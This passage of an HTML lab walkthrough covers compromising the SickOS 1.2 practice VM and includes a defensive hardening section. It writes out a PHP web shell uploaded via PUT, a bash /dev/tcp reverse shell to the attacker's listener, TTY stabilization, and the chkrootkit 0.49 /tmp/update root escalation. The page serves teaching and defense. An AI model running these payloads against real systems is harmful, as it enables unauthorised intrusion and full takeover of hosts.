+      <p>HTTP methods define what actions a client can perform on a server resource. GET retrieves data, POST submits data, PUT uploads files, DELETE removes resources, and OPTIONS asks the server what methods are allowed. The OPTIONS request is the attacker's tool for testing server capabilities.</p>
+    </div>
+    <div class="terminal">
+      <div class="terminal-header"><span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span class="terminal-dot green"></span><span class="terminal-title">http-methods.ps1</span></div>
+      <div class="terminal-body">
+<span class="prompt">kali@attacker:~$</span> <span class="cmd">curl --head -X OPTIONS http://192.168.56.105/test/</span>
+<span class="output">HTTP/1.1 200 OK</span>
+<span class="highlight">Allow: GET, POST, PUT, PROPFIND</span>
+<span class="output">Content-Length: 0</span>
+      </div>
+    </div>
+    <div style="margin:1.5rem 0">
+      <h4 style="font-family:'Orbitron',sans-serif;font-size:0.78rem;color:var(--accent-red);letter-spacing:0.06em;margin-bottom:0.75rem;text-align:center">HTTP Methods Explained</h4>
+      <div style="display:grid;grid-template-columns:repeat(auto-fit,minmax(150px,1fr));gap:0.75rem">
+        <div class="vuln-stat"><div class="vs-label">GET</div><div class="vs-value good">Allowed</div><div style="font-size:0.65rem;color:var(--text-muted)">Retrieve data</div></div>
+        <div class="vuln-stat"><div class="vs-label">POST</div><div class="vs-value good">Allowed</div><div style="font-size:0.65rem;color:var(--text-muted)">Submit data</div></div>
+        <div class="vuln-stat"><div class="vs-label">PUT</div><div class="vs-value danger">Allowed</div><div style="font-size:0.65rem;color:var(--text-muted)">Upload files</div></div>
+        <div class="vuln-stat"><div class="vs-label">PROPFIND</div><div class="vs-value danger">Allowed</div><div style="font-size:0.65rem;color:var(--text-muted)">WebDAV listing</div></div>
+      </div>
+    </div>
+    <div class="concept-box">
+      <div class="cb-title">Why PUT is Dangerous</div>
+      <div class="cb-body">PUT allows uploading files to the server without authentication. An attacker can place a web shell in the /test/ directory and access it through the browser. Once executable code is uploaded, Remote Code Execution is achieved. PROPFIND further confirms WebDAV file management capabilities are enabled.</div>
+    </div>
+    <div style="margin:1.5rem 0">
+      <h4 style="font-family:'Orbitron',sans-serif;font-size:0.78rem;color:var(--accent-red);letter-spacing:0.06em;margin-bottom:0.75rem;text-align:center">Discovery Chain</h4>
+      <div class="diagram">
+        <div class="diagram-node">/test/ Found</div>
+        <div class="diagram-arrow">-></div>
+        <div class="diagram-node diagram-highlight">OPTIONS Request</div>
+        <div class="diagram-arrow">-></div>
+        <div class="diagram-node">PUT Allowed</div>
+        <div class="diagram-arrow">-></div>
+        <div class="diagram-node diagram-highlight">File Upload Possible</div>
+        <div class="diagram-arrow">-></div>
+        <div class="diagram-node">Exploitation Path</div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<section class="section" id="webshell">
+  <div class="section-inner">
+    <div class="section-header">
+      <div class="section-number">Section 07</div>
+      <h2>Web Shell Creation &amp; Upload</h2>
+      <p>With PUT confirmed as enabled, the attacker creates a minimal PHP web shell and uploads it to the server. This shell will provide command execution capabilities.</p>
+    </div>
+    <div class="info-card">
+      <h3>What is a Web Shell?</h3>
+      <p>A web shell is a script placed on a web server that allows execution of system commands through HTTP requests. The attacker sends a command as a URL parameter, the server executes it, and the output is returned in the HTTP response. This provides Remote Code Execution (RCE) through the web interface.</p>
+    </div>
+    <div class="terminal">
+      <div class="terminal-header"><span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span class="terminal-dot green"></span><span class="terminal-title">create-upload.ps1</span></div>
+      <div class="terminal-body">
+<span class="output">[Step 1: Create web shell]</span>
+<span class="prompt">kali@attacker:~$</span> <span class="cmd">echo '<?php echo shell_exec($_GET["cmd"]); ?>' > exec.php</span>
+
+<span class="output">[Step 2: Upload via PUT]</span>
+<span class="prompt">kali@attacker:~$</span> <span class="cmd">curl -X PUT -H "Expect:" http://192.168.56.105/test/exec.php -d @exec.php</span>
+<span class="success">HTTP/1.1 200 OK</span>
+<span class="output">File uploaded successfully.</span>
+
+<span class="output">[Step 3: Verify RCE]</span>
+<span class="prompt">kali@attacker:~$</span> <span class="cmd">curl "http://192.168.56.105/test/exec.php?cmd=whoami"</span>
+<span class="success">www-data</span>
+      </div>
+    </div>
+    <div style="margin:1.5rem 0">
+      <h4 style="font-family:'Orbitron',sans-serif;font-size:0.78rem;color:var(--accent-red);letter-spacing:0.06em;margin-bottom:0.75rem;text-align:center">Upload Command Breakdown</h4>
+      <div style="display:grid;grid-template-columns:repeat(auto-fit,minmax(160px,1fr));gap:0.75rem">
+        <div class="vuln-stat"><div class="vs-label">-X PUT</div><div class="vs-value info">PUT method</div><div style="font-size:0.65rem;color:var(--text-muted)">Upload file</div></div>
+        <div class="vuln-stat"><div class="vs-label">-H "Expect:"</div><div class="vs-value info">Remove header</div><div style="font-size:0.65rem;color:var(--text-muted)">Fix compatibility</div></div>
+        <div class="vuln-stat"><div class="vs-label">-d @exec.php</div><div class="vs-value info">File content</div><div style="font-size:0.65rem;color:var(--text-muted)">Send file body</div></div>
+        <div class="vuln-stat"><div class="vs-label">RCE</div><div class="vs-value danger">Confirmed</div><div style="font-size:0.65rem;color:var(--text-muted)">www-data access</div></div>
+      </div>
+    </div>
+    <div class="concept-box">
+      <div class="cb-title">The Web Shell Code</div>
+      <div class="cb-body"><span class="inline-code">&lt;?php echo shell_exec($_GET['cmd']); ?&gt;</span> is a minimal PHP web shell. It reads the 'cmd' parameter from the URL using <span class="inline-code">$_GET</span>, passes it to <span class="inline-code">shell_exec()</span> for OS execution, and <span class="inline-code">echo</span> prints the output to the browser. This is intentionally short and simple for reliable deployment.</div>
+    </div>
+    <div class="card-grid">
+      <div class="card reveal"><div class="card-icon">C</div><h3>Create Payload</h3><p>The nano editor or echo command creates exec.php with the minimal PHP web shell code. The file is saved locally on the attacker machine before upload.</p></div>
+      <div class="card reveal"><div class="card-icon">U</div><h3>Upload via PUT</h3><p>Curl sends the file using the PUT method to /test/exec.php. The -H "Expect:" flag prevents compatibility issues with the lighttpd server.</p></div>
+      <div class="card reveal"><div class="card-icon">V</div><h3>Verify Execution</h3><p>Requesting exec.php?cmd=whoami returns www-data, confirming the web shell works and commands execute on the target system.</p></div>
+    </div>
+  </div>
+</section>
+
+<section class="section section-alt" id="reverse-shell">
+  <div class="section-inner-full">
+    <div class="section-header">
+      <div class="section-number">Section 08</div>
+      <h2>Reverse Shell Acquisition</h2>
+      <p>Web shell access is limited to one command per request. A reverse shell provides continuous interactive access to the target system.</p>
+    </div>
+    <div class="info-card">
+      <h3>What is a Reverse Shell?</h3>
+      <p>A reverse shell is a connection initiated from the target machine back to the attacker. This bypasses inbound firewall restrictions because the target initiates the outbound connection. The attacker listens on a port and the target connects to it, providing interactive shell access.</p>
+    </div>
+    <div class="terminal">
+      <div class="terminal-header"><span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span class="terminal-dot green"></span><span class="terminal-title">reverse-shell.ps1</span></div>
+      <div class="terminal-body">
+<span class="output">[Attacker: Start listener]</span>
+<span class="prompt">kali@attacker:~$</span> <span class="cmd">nc -lvp 443</span>
+<span class="output">listening on [any] 443 ...</span>
+
+<span class="output">[Target: Trigger reverse shell via web shell]</span>
+<span class="prompt">kali@attacker:~$</span> <span class="cmd">curl "http://192.168.56.105/test/exec.php?cmd=bash%20-c%20%27bash%20-i%20%3E%26%20/dev/tcp/192.168.56.1/443%200%3E%261%27"</span>
+
+<span class="output">[Listener receives connection]</span>
+<span class="success">connect to [192.168.56.1] from [192.168.56.105]</span>
+<span class="highlight">www-data@sickos:/var/www/test$</span> <span class="cmd">whoami</span>
+<span class="success">www-data</span>
+      </div>
+    </div>
+    <div style="margin:1.5rem 0">
+      <h4 style="font-family:'Orbitron',sans-serif;font-size:0.78rem;color:var(--accent-red);letter-spacing:0.06em;margin-bottom:0.75rem;text-align:center">Reverse Shell Payload Breakdown</h4>
+      <div style="display:grid;grid-template-columns:repeat(auto-fit,minmax(170px,1fr));gap:0.75rem">
+        <div class="vuln-stat"><div class="vs-label">bash -c</div><div class="vs-value info">Run command</div><div style="font-size:0.65rem;color:var(--text-muted)">Execute string as bash</div></div>
+        <div class="vuln-stat"><div class="vs-label">bash -i</div><div class="vs-value info">Interactive</div><div style="font-size:0.65rem;color:var(--text-muted)">Interactive shell mode</div></div>
+        <div class="vuln-stat"><div class="vs-label">&>/dev/tcp/</div><div class="vs-value info">TCP redirect</div><div style="font-size:0.65rem;color:var(--text-muted)">Redirect I/O over TCP</div></div>
+        <div class="vuln-stat"><div class="vs-label">0>&1</div><div class="vs-value info">Stream merge</div><div style="font-size:0.65rem;color:var(--text-muted)">Merge stdin/stdout</div></div>
+      </div>
+    </div>
+    <div class="concept-box">
+      <div class="cb-title">URL Encoding Required</div>
+      <div class="cb-body">Web shells execute commands through HTTP parameters, not a real terminal. Special characters like &, >, and spaces must be URL-encoded. The payload <span class="inline-code">bash -c 'bash -i >& /dev/tcp/IP/PORT 0>&1'</span> is encoded as <span class="inline-code">bash%20-c%20%27bash%20-i%20%3E%26%20/dev/tcp/...%27</span> for HTTP transmission.</div>
+    </div>
+    <div class="card-grid">
+      <div class="card reveal"><div class="card-icon">N</div><h3>Netcat Listener</h3><p>nc -lvp 443 listens for inbound connections on port 443. HTTPS traffic is commonly allowed through firewalls, making port 443 a reliable choice for reverse shells.</p></div>
+      <div class="card reveal"><div class="card-icon">B</div><h3>Bash TCP Connection</h3><p>Bash's /dev/tcp feature creates a TCP connection. The target connects to the attacker's IP and port, then redirects its shell input/output through this connection.</p></div>
+      <div class="card reveal"><div class="card-icon">I</div><h3>Interactive Access</h3><p>The reverse shell provides a continuous interactive session. Commands can be executed freely without sending individual HTTP requests for each command.</p></div>
+    </div>
+  </div>
+</section>
+
+<section class="section" id="stabilization">
+  <div class="section-inner">
+    <div class="section-header">
+      <div class="section-number">Section 09</div>
+      <h2>Shell Stabilization</h2>
+      <p>Raw reverse shells obtained via Netcat are unstable and lack terminal features. Stabilization converts the shell into a fully interactive TTY terminal.</p>
+    </div>
+    <div class="info-card">
+      <h3>Why Shell Stabilization is Required</h3>
+      <p>Netcat reverse shells are non-interactive. They lack job control, terminal echo, signal handling, and proper input processing. Commands like su, nano, vim, and scripts that require interactive input will fail. Python's PTY module creates a pseudo-terminal that provides full terminal functionality.</p>
+    </div>
+    <div class="terminal">
+      <div class="terminal-header"><span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span class="terminal-dot green"></span><span class="terminal-title">stabilize.ps1</span></div>
+      <div class="terminal-body">
+<span class="output">[Step 1: Spawn PTY on target]</span>
+<span class="highlight">www-data@sickos:/var/www/test$</span> <span class="cmd">python -c 'import pty; pty.spawn("/bin/bash")'</span>
+<span class="output">[Upgraded to pseudo-terminal]</span>
+
+<span class="output">[Step 2: Background shell (Ctrl+Z on attacker)]</span>
+<span class="output">[1] + Stopped</span>
+
+<span class="output">[Step 3: Fix terminal settings on attacker]</span>
+<span class="prompt">kali@attacker:~$</span> <span class="cmd">stty raw -echo; fg</span>
+
+<span class="output">[Step 4: Reset terminal]</span>
+<span class="highlight">www-data@sickos:/var/www/test$</span> <span class="cmd">reset</span>
+      </div>
+    </div>
+    <div style="margin:1.5rem 0">
+      <h4 style="font-family:'Orbitron',sans-serif;font-size:0.78rem;color:var(--accent-red);letter-spacing:0.06em;margin-bottom:0.75rem;text-align:center">Stabilization Flow</h4>
+      <div class="diagram">
+        <div class="diagram-node">Raw Netcat Shell</div>
+        <div class="diagram-arrow">-></div>
+        <div class="diagram-node diagram-highlight">Python PTY Spawn</div>
+        <div class="diagram-arrow">-></div>
+        <div class="diagram-node">stty raw -echo</div>
+        <div class="diagram-arrow">-></div>
+        <div class="diagram-node diagram-highlight">Full TTY Terminal</div>
+      </div>
+    </div>
+    <div class="card-grid">
+      <div class="card reveal"><div class="card-icon">P</div><h3>Python PTY</h3><p>python -c 'import pty; pty.spawn("/bin/bash")' creates a pseudo-terminal. The PTY module provides terminal emulation that allows interactive programs to function correctly.</p></div>
+      <div class="card reveal"><div class="card-icon">T</div><h3>Terminal Fixes</h3><p>stty raw -echo on the attacker's terminal prevents character duplication and echo issues. The fg command brings the shell back to the foreground after backgrounding.</p></div>
+      <div class="card reveal"><div class="card-icon">R</div><h3>Reset</h3><p>The reset command reinitializes the terminal environment. This fixes any display issues and ensures proper terminal behavior for all subsequent commands.</p></div>
+    </div>
+  </div>
+</section>
+
+<section class="section section-alt" id="system-enum">
+  <div class="section-inner-full">
+    <div class="section-header">
+      <div class="section-number">Section 10</div>
+      <h2>System Enumeration</h2>
+      <p>With a stable shell, the attacker systematically enumerates the system to identify privilege escalation vectors. Every piece of information guides the next step.</p>
+    </div>
+    <div class="info-card">
+      <h3>Why Enumeration is Critical</h3>
+      <p>Enumeration is the systematic process of gathering information about the target system. The attacker checks the kernel version, OS release, installed programs, running processes, writable directories, and scheduled tasks. This information reveals whether privilege escalation paths exist.</p>
+    </div>
+    <div class="terminal">
+      <div class="terminal-header"><span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span class="terminal-dot green"></span><span class="terminal-title">system-enum.ps1</span></div>
+      <div class="terminal-body">
+<span class="highlight">www-data@sickos:/var/www/test$</span> <span class="cmd">uname -a</span>
+<span class="output">Linux sickos 3.11.6-4-generic #1 SMP Wed Oct 21 13:19:18 UTC 2015 i686</span>
+
+<span class="highlight">www-data@sickos:/var/www/test$</span> <span class="cmd">cat /etc/os-release</span>
+<span class="output">NAME="Ubuntu"</span>
+<span class="output">VERSION="12.04.5 LTS (Precise Pangolin)"</span>
+
+<span class="highlight">www-data@sickos:/var/www/test$</span> <span class="cmd">id</span>
+<span class="output">uid=33(www-data) gid=33(www-data) groups=33(www-data)</span>
+
+<span class="highlight">www-data@sickos:/var/www/test$</span> <span class="cmd">which chkrootkit</span>
+<span class="success">/usr/sbin/chkrootkit</span>
+
+<span class="highlight">www-data@sickos:/var/www/test$</span> <span class="cmd">chkrootkit -V</span>
+<span class="success">chkrootkit 0.49</span>
+      </div>
+    </div>
+    <div style="margin:1.5rem 0">
+      <div style="display:grid;grid-template-columns:repeat(auto-fit,minmax(200px,1fr));gap:1rem">
+        <div class="vuln-stat"><div class="vs-label">OS</div><div class="vs-value danger">Ubuntu 12.04</div><div style="font-size:0.7rem;color:var(--text-muted)">End of life - outdated</div></div>
+        <div class="vuln-stat"><div class="vs-label">User</div><div class="vs-value">www-data</div><div style="font-size:0.7rem;color:var(--text-muted)">Low privilege web user</div></div>
+        <div class="vuln-stat"><div class="vs-label">chkrootkit</div><div class="vs-value danger">0.49</div><div style="font-size:0.7rem;color:var(--text-muted)">Known vulnerable version</div></div>
+      </div>
+    </div>
+    <div class="concept-box">
+      <div class="cb-title">Critical Finding: chkrootkit 0.49</div>
+      <div class="cb-body">chkrootkit is a rootkit detection tool that scans the system for suspicious files. Version 0.49 contains a known vulnerability: it executes a script at <span class="inline-code">/tmp/update</span> without validation. Since /tmp is world-writable, any user can create this file. chkrootkit runs as root via cron, meaning the script executes with root privileges.</div>
+    </div>
+  </div>
+</section>
+
+<section class="section" id="privesc">
+  <div class="section-inner">
+    <div class="section-header">
+      <div class="section-number">Section 11</div>
+      <h2>Privilege Escalation via chkrootkit</h2>
+      <p>The chkrootkit 0.49 vulnerability allows a low-privilege user to execute code as root by writing to a predictable file path that a root cron job executes.</p>
+    </div>
+    <div class="info-card">
+      <h3>Understanding the Vulnerability</h3>
+      <p>chkrootkit contains unsafe logic: it checks for the existence of /tmp/update and executes it if found. The /tmp directory is world-writable, meaning any user on the system can create files there. chkrootkit is typically run by a cron job as root. By creating a malicious script at /tmp/update containing a reverse shell payload, the attacker gains root access when the cron job executes.</p>
+    </div>
+    <div class="terminal">
+      <div class="terminal-header"><span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span class="terminal-dot green"></span><span class="terminal-title">privesc.ps1</span></div>
+      <div class="terminal-body">
+<span class="output">[Step 1: Create malicious script]</span>
+<span class="highlight">www-data@sickos:/var/www/test$</span> <span class="cmd">echo '#!/bin/bash</span>
+<span class="cmd">bash -i >& /dev/tcp/192.168.56.1/443 0>&1' > /tmp/update</span>
+
+<span class="highlight">www-data@sickos:/var/www/test$</span> <span class="cmd">chmod +x /tmp/update</span>
+
+<span class="output">[Step 2: Attacker starts listener]</span>
+<span class="prompt">kali@attacker:~$</span> <span class="cmd">nc -lvp 443</span>
+
+<span class="output">[Step 3: Wait for cron execution]</span>
+<span class="success">connect to [192.168.56.1] from [192.168.56.105]</span>
+<span class="highlight">root@sickos:/root#</span> <span class="cmd">whoami</span>
+<span class="success">root</span>
+      </div>
+    </div>
+    <div style="margin:1.5rem 0">
+      <h4 style="font-family:'Orbitron',sans-serif;font-size:0.78rem;color:var(--accent-red);letter-spacing:0.06em;margin-bottom:0.75rem;text-align:center">Privilege Escalation Chain</h4>
+      <div class="diagram">
+        <div class="diagram-node">/tmp is World-Writable</div>
+        <div class="diagram-arrow">-></div>
+        <div class="diagram-node diagram-highlight">Write /tmp/update</div>
+        <div class="diagram-arrow">-></div>
+        <div class="diagram-node">Cron Runs chkrootkit</div>
+        <div class="diagram-arrow">-></div>
+        <div class="diagram-node diagram-highlight">Root Executes Script</div>
+        <div class="diagram-arrow">-></div>
+        <div class="diagram-node">Root Shell</div>
+      </div>
+    </div>
+    <div class="card-grid">
+      <div class="card reveal"><div class="card-icon">C</div><h3>Cron Job Mechanism</h3><p>A scheduled cron job runs chkrootkit at regular intervals. The job executes with root privileges because it is configured in the root crontab. The attacker has no control over timing but can predict execution.</p></div>
+      <div class="card reveal"><div class="card-icon">T</div><h3>/tmp World-Writable</h3><p>The /tmp directory allows any user to create files. No special permissions are required. This is a standard Linux configuration that becomes dangerous when combined with unsafe script execution.</p></div>
+      <div class="card reveal"><div class="card-icon">R</div><h3>Root Execution</h3><p>chkrootkit runs as root and executes /tmp/update without verifying its contents. The script inherits root privileges, providing immediate escalation from www-data to root.</p></div>
+    </div>
+  </div>
+</section>
+
+<section class="section section-alt" id="root-access">
+  <div class="section-inner-full">
+    <div class="section-header">
+      <div class="section-number">Section 12</div>
+      <h2>Root Access &amp; Flag Retrieval</h2>
+      <p>With root privileges, the attacker confirms identity and retrieves the flag from /root, proving complete system compromise.</p>
+    </div>
+    <div class="info-card">
+      <h3>What Root Access Means</h3>
+      <p>Root is the superuser with UID 0. Root has unrestricted access to all files, processes, and system functions. Achieving root means the attacker has complete control over the target system.</p>
+    </div>
+    <div class="terminal">
+      <div class="terminal-header"><span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span class="terminal-dot green"></span><span class="terminal-title">root-flag.ps1</span></div>
+      <div class="terminal-body">
+<span class="success">root@sickos:~#</span> <span class="cmd">whoami</span>
+<span class="success">root</span>
+<span class="success">root@sickos:~#</span> <span class="cmd">id</span>
+<span class="output">uid=0(root) gid=0(root) groups=0(root)</span>
+<span class="success">root@sickos:~#</span> <span class="cmd">cat /root/flag.txt</span>
+<span class="success">[Flag Retrieved - Full System Compromise]</span>
+      </div>
+    </div>
+    <div style="margin:1.5rem 0">
+      <div style="display:grid;grid-template-columns:repeat(auto-fit,minmax(180px,1fr));gap:1rem">
+        <div class="vuln-stat"><div class="vs-label">User</div><div class="vs-value danger">root</div></div>
+        <div class="vuln-stat"><div class="vs-label">UID</div><div class="vs-value danger">0</div></div>
+        <div class="vuln-stat"><div class="vs-label">Privilege</div><div class="vs-value danger">UNRESTRICTED</div></div>
+        <div class="vuln-stat"><div class="vs-label">Status</div><div class="vs-value danger">COMPROMISED</div></div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<section class="section" id="chain-viz">
+  <div class="section-inner">
+    <div class="section-header">
+      <div class="section-number">Section 13</div>
+      <h2>Attack Chain Visualization</h2>
+      <p>The complete attack chain from initial reconnaissance to root access. Each phase depends on information discovered in the previous step.</p>
+    </div>
+    <div class="concept-box">
+      <div class="cb-title">How the Chain Works</div>
+      <div class="cb-body">Discovery finds the target. Enumeration reveals the web server. Web enumeration discovers /test/. HTTP method analysis confirms PUT upload. Web shell upload provides RCE. Reverse shell upgrades the access. System enumeration finds chkrootkit. Cron exploitation escalates to root. Each vulnerability alone is limited; chained together they achieve complete compromise.</div>
+    </div>
+    <div class="attack-chain">
+      <div class="chain-item"><span class="ci-icon">01</span> Reconnaissance</div>
+      <div class="chain-arrow">V</div>
+      <div class="chain-item"><span class="ci-icon">02</span> Service Enumeration</div>
+      <div class="chain-arrow">V</div>
+      <div class="chain-item"><span class="ci-icon">03</span> /test/ Discovery</div>
+      <div class="chain-arrow">V</div>
+      <div class="chain-item"><span class="ci-icon">04</span> PUT Method Upload</div>
+      <div class="chain-arrow">V</div>
+      <div class="chain-item"><span class="ci-icon">05</span> Web Shell Execution</div>
+      <div class="chain-arrow">V</div>
+      <div class="chain-item"><span class="ci-icon">06</span> Reverse Shell</div>
+      <div class="chain-arrow">V</div>
+      <div class="chain-item"><span class="ci-icon">07</span> System Enumeration</div>
+      <div class="chain-arrow">V</div>
+      <div class="chain-item"><span class="ci-icon">08</span> chkrootkit Exploit</div>
+      <div class="chain-arrow">V</div>
+      <div class="chain-item" style="border-color:var(--accent-red);color:var(--accent-red);background:rgba(255,26,58,0.06)"><span class="ci-icon">09</span> Root Access</div>
+    </div>
+  </div>
+</section>
+
+<section class="section section-alt" id="defense">
+  <div class="section-inner-full">
+    <div class="section-header">
+      <div class="section-number">Section 14</div>
+      <h2>Defensive Security Perspective</h2>
+      <p>Each phase of this attack could have been prevented with proper security controls. Understanding these defenses is the most important lesson.</p>
+    </div>
+    <div class="info-card">
+      <h3>Breaking the Attack Chain</h3>
+      <p>The attack succeeded because multiple weaknesses aligned: a hidden test directory with PUT enabled, no authentication for uploads, PHP execution in upload directories, an outdated chkrootkit version, a world-writable /tmp directory, and a root cron job executing untrusted scripts. Eliminating any single weakness would have prevented the compromise.</p>
+    </div>
+    <div class="defense-grid">
+      <div class="defense-card">
+        <div class="dc-title">Disable Unused HTTP Methods</div>
+        <div class="dc-why">Why: PUT and PROPFIND enabled file upload without authentication</div>
+        <div class="dc-fix">Fix: Disable PUT, DELETE, PROPFIND in web server config. Restrict WebDAV features to authenticated users only.</div>
+      </div>
+      <div class="defense-card">
+        <div class="dc-title">Remove Test Directories</div>
+        <div class="dc-why">Why: /test/ directory exposed development functionality to the public internet</div>
+        <div class="dc-fix">Fix: Remove test and development directories from production servers. Use separate staging environments for testing.</div>
+      </div>
+      <div class="defense-card">
+        <div class="dc-title">Restrict Upload Execution</div>
+        <div class="dc-why">Why: Uploaded PHP files executed as scripts, enabling remote code execution</div>
+        <div class="dc-fix">Fix: Disable script execution in upload directories. Use Content-Disposition headers to force downloads instead of execution.</div>
+      </div>
+      <div class="defense-card">
+        <div class="dc-title">Patch Management</div>
+        <div class="dc-why">Why: chkrootkit 0.49 has known privilege escalation vulnerability</div>
+        <div class="dc-fix">Fix: Update chkrootkit to latest version. Subscribe to vulnerability notifications for installed software.</div>
+      </div>
+      <div class="defense-card">
+        <div class="dc-title">Secure Cron Jobs</div>
+        <div class="dc-why">Why: Root cron job executed untrusted script from world-writable /tmp directory</div>
+        <div class="dc-fix">Fix: Do not execute scripts from world-writable paths in privileged cron jobs. Verify script integrity before execution.</div>
+      </div>
+      <div class="defense-card">
+        <div class="dc-title">Least Privilege</div>
+        <div class="dc-why">Why: Web server runs as www-data with ability to write to /tmp and execute commands</div>
+        <div class="dc-fix">Fix: Restrict web server user privileges. Use separate restricted users for different services. Disable shell access for web users.</div>
+      </div>
+    </div>
+    <div style="display:grid;grid-template-columns:1fr 1fr;gap:1.5rem;margin-top:2rem">
+      <div style="background:var(--bg-card);border:1px solid var(--border-color);border-radius:var(--radius);padding:1.5rem">
+        <h4 style="font-family:'Orbitron',sans-serif;font-size:0.8rem;color:var(--accent-red);letter-spacing:0.06em;margin-bottom:0.75rem">Before Hardening</h4>
+        <ul style="list-style:none;font-size:0.85rem;color:var(--text-secondary);line-height:2">
+          <li style="color:var(--accent-red)">X PUT enabled on /test/ without auth</li>
+          <li style="color:var(--accent-red)">X PHP execution in upload directory</li>
+          <li style="color:var(--accent-red)">X chkrootkit 0.49 outdated</li>
+          <li style="color:var(--accent-red)">X Cron executes /tmp/update as root</li>
+          <li style="color:var(--accent-red)">X /tmp world-writable with no restrictions</li>
+        </ul>
+      </div>
+      <div style="background:var(--bg-card);border:1px solid #00ff8833;border-radius:var(--radius);padding:1.5rem">
+        <h4 style="font-family:'Orbitron',sans-serif;font-size:0.8rem;color:#00ff88;letter-spacing:0.06em;margin-bottom:0.75rem">After Hardening</h4>
+        <ul style="list-style:none;font-size:0.85rem;color:var(--text-secondary);line-height:2">
+          <li style="color:#00ff88">V HTTP methods restricted to GET/POST only</li>
+          <li style="color:#00ff88">V Script execution disabled in upload dirs</li>
+          <li style="color:#00ff88">V chkrootkit updated to latest patched version</li>
+          <li style="color:#00ff88">V Cron scripts use verified, read-only paths</li>
+          <li style="color:#00ff88">V /tmp mounted with noexec,nosuid flags</li>
+        </ul>
+      </div>
+    </div>
+  </div>
+</section>
+
+<section class="section" id="labs">
+  <div class="section-inner">
+    <div class="section-header">
+      <div class="section-number">Section 15</div>
+      <h2>Interactive Simulations</h2>
+      <p>Practice your understanding with educational simulations covering the key phases of the SICKOS 1.2 penetration testing workflow.</p>
+    </div>
+    <div class="labs-grid">
+      <div class="lab-panel">
+        <h4>Nmap Service Scan</h4>
+        <p>Run service enumeration against the target</p>
+        <button class="lab-btn" onclick="runServiceSim()">Scan</button>
+        <div class="lab-result" id="serviceOutput"></div>
+      </div>
+      <div class="lab-panel">
+        <h4>Web Enumeration Simulator</h4>
+        <p>Discover hidden directories</p>
+        <button class="lab-btn" onclick="runWebEnumSim()">Enumerate</button>
+        <div class="lab-result" id="webEnumOutput"></div>
+      </div>
+      <div class="lab-panel">
+        <h4>HTTP Method Check</h4>
+        <p>Test allowed methods on /test/</p>
+        <button class="lab-btn" onclick="runMethodSim()">Test Methods</button>
+        <div class="lab-result" id="methodOutput"></div>
+      </div>
+      <div class="lab-panel">
+        <h4>Web Shell Upload</h4>
+        <p>Upload and execute a web shell</p>
+        <button class="lab-btn" onclick="runUploadSim()">Upload &amp; Execute</button>
+        <div class="lab-result" id="uploadOutput"></div>
+      </div>
+      <div class="lab-panel">
+        <h4>Reverse Shell Simulator</h4>
+        <p>Trigger reverse shell connection</p>
+        <div style="display:grid;grid-template-columns:1fr 1fr;gap:0.5rem">
+          <input type="text" id="revIP" placeholder="Attacker IP" class="lab-input" value="192.168.56.1">
+          <input type="text" id="revPort" placeholder="Port" class="lab-input" value="443">
+        </div>
+        <button class="lab-btn" onclick="runReverseSim()">Trigger Shell</button>
+        <div class="lab-result" id="reverseOutput"></div>
+      </div>
+      <div class="lab-panel">
+        <h4>Privilege Escalation</h4>
+        <p>Simulate the chkrootkit cron exploit</p>
+        <button class="lab-btn" onclick="runPrivescSim()">Exploit</button>
+        <div class="lab-result" id="privescOutput"></div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<section class="section section-alt" id="conclusion">
+  <div class="section-inner">
+    <div class="section-header">
+      <div class="section-number">Section 16</div>
+      <h2>Final Lessons Learned</h2>
+      <p>This walkthrough demonstrated how web server misconfiguration, combined with an outdated system tool and insecure cron job design, leads to complete system compromise.</p>
+    </div>
+    <div class="concept-box">
+      <div class="cb-title">Key Takeaways</div>
+      <div class="cb-body">Hidden directories must be secured or removed. HTTP methods should be restricted to only what is necessary. Upload directories must never allow script execution. World-writable /tmp directories and root cron jobs that execute unverified scripts are a dangerous combination. Privilege escalation is not always about kernel exploits — sometimes it is about understanding how existing tools work and where they are vulnerable.</div>
+    </div>
+    <div class="conclusion-chain">
+      <div class="chain-node">Discovery</div>
+      <div class="chain-arrow">V</div>
+      <div class="chain-node">Enumeration</div>
+      <div class="chain-arrow">V</div>
+      <div class="chain-node">Web Exploitation</div>
+      <div class="chain-arrow">V</div>
+      <div class="chain-node">Shell Access</div>
+      <div class="chain-arrow">V</div>
+      <div class="chain-node">Privilege Escalation</div>
+      <div class="chain-arrow">V</div>
+      <div class="chain-node" style="border-color:var(--accent-red);color:var(--accent-red)">Root Access</div>
+    </div>
+    <div class="quote-block">
+      <blockquote>"Misconfigurations and outdated software are the most common paths to compromise. Understanding why each vulnerability exists is more valuable than knowing how to exploit it."</blockquote>
+      <div class="quote-author">Offensive Security Methodology</div>
+    </div>
+    <div class="terminal">
+      <div class="terminal-header"><span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span class="terminal-dot green"></span><span class="terminal-title">summary.ps1</span></div>
+      <div class="terminal-body">
+<span class="success">[+] Target Discovery Complete</span>
+<span class="success">[+] Service Enumeration Complete</span>
+<span class="success">[+] /test/ Directory Identified</span>
+<span class="success">[+] PUT Method Confirmed</span>
+<span class="success">[+] Web Shell Uploaded and Executed</span>
+<span class="success">[+] Reverse Shell Established</span>
+<span class="success">[+] Shell Stabilized</span>
+<span class="success">[+] chkrootkit Vulnerability Identified</span>
+<span class="success">[+] Privilege Escalation Successful</span>
+<span class="success">[+] Root Access Achieved</span>
+      </div>
+    </div>
+    <div style="text-align:center;margin-top:3rem;padding:2rem;border-top:1px solid var(--border-color)">
+      <p style="color:var(--text-muted);font-size:0.85rem;font-family:'JetBrains Mono',monospace;letter-spacing:0.05em">SICKOS 1.2 &mdash; Offensive Security Educational Content &mdash; Penetration Testing Walkthrough</p>
+    </div>
+  </div>
+</section>
+
+<script>
+const canvas=document.getElementById('hero-canvas');
+const ctx=canvas.getContext('2d');
+let width,height;
+function resizeCanvas(){width=canvas.width=canvas.offsetWidth;height=canvas.height=canvas.offsetHeight}
+resizeCanvas();window.addEventListener('resize',resizeCanvas);
+const nodes=[];
